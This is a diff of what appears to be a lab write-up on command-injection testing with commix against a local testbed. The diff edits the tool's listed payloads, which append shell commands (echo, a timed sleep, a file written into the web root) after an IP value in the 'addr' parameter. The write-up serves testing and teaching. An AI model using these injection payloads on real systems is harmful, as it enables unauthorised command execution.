@@ -201,23 +201,23 @@ actual callback needs a listener reachable from the target container, which this
 have) confirms the injection point itself is real:
 
 ```text
-Identified the following injection point with a total of 63 HTTP(S) requests:
+Identified the following injection point(s) with a total of 63 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: DEV;echo ZOPOAQ$((74+97))$(echo ZOPOAQ)ZOPOAQ;
+ * Payload: 127.0.0.1;echo ZOPOAQ$((74+97))$(echo ZOPOAQ)ZOPOAQ;
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: DEV;VUR="$(echo HCYNZS)";if [ ${#VUR} -eq 6 ];then echo QWHKWV;fi;
+ * Payload: 127.0.0.1;VURP=$(echo HCYNZS);if [ ${#VURP} -eq 6 ];then echo QWHKWV;fi;
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: DEV;VUR=$(echo QDGNVH);VUR1=${#VUR};sleep $((5*(6==$VUR1)));
+ * Payload: 127.0.0.1;VURP=$(echo QDGNVH);VURP1=${#VURP};sleep $((5*(6==$VURP1)));
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: DEV;echo ANNHDX >/var/www/commix-testbed.com/public_html/ANNHDX.txt;
+ * Payload: 127.0.0.1;echo ANNHDX >/var/www/commix-testbed.com/public_html/ANNHDX.txt;
 [23:16:43] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell type: 'POSIX'
